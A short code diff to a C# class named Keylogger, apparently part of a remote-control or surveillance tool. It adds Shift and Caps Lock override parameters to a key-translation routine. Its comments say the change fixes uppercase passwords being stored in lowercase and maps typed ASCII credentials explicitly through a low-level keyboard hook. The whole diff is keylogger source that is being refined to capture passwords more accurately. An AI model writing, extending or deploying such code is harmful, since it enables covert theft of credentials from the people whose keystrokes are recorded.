@@ -1448,7 +1448,10 @@ public sealed class Keylogger : IDisposable
             : char.ToUpperInvariant(processName[0]) + processName[1..];
     }
 
-    internal string? TranslateKey(uint vk, uint scan)
+    internal string? TranslateKey(uint vk, uint scan) =>
+        TranslateKey(vk, scan, shiftOverride: null, capsOverride: null);
+
+    internal string? TranslateKey(uint vk, uint scan, bool? shiftOverride, bool? capsOverride)
     {
         // Literal Unicode injection (SendInput KEYEVENTF_UNICODE, used by remote
         // keyboard control and the secure-desktop relay) is reported to hook callbacks
@@ -1488,8 +1491,8 @@ public sealed class Keylogger : IDisposable
         // GetKeyboardState inside a low-level hook can lag the Shift/Caps state that was
         // current when the key was pressed, which used to store uppercase passwords in
         // lowercase. Read the live key state and map ASCII credentials explicitly.
-        var shift = (GetAsyncKeyState(0x10) & 0x8000) != 0;
-        var caps = (GetKeyState(0x14) & 0x0001) != 0;
+        var shift = shiftOverride ?? (GetAsyncKeyState(0x10) & 0x8000) != 0;
+        var caps = capsOverride ?? (GetKeyState(0x14) & 0x0001) != 0;
         var ctrl = (GetAsyncKeyState(0x11) & 0x8000) != 0;
         var alt = (GetAsyncKeyState(0x12) & 0x8000) != 0;
         keyboardState[0x10] = (byte)(shift ? 0x80 : 0);
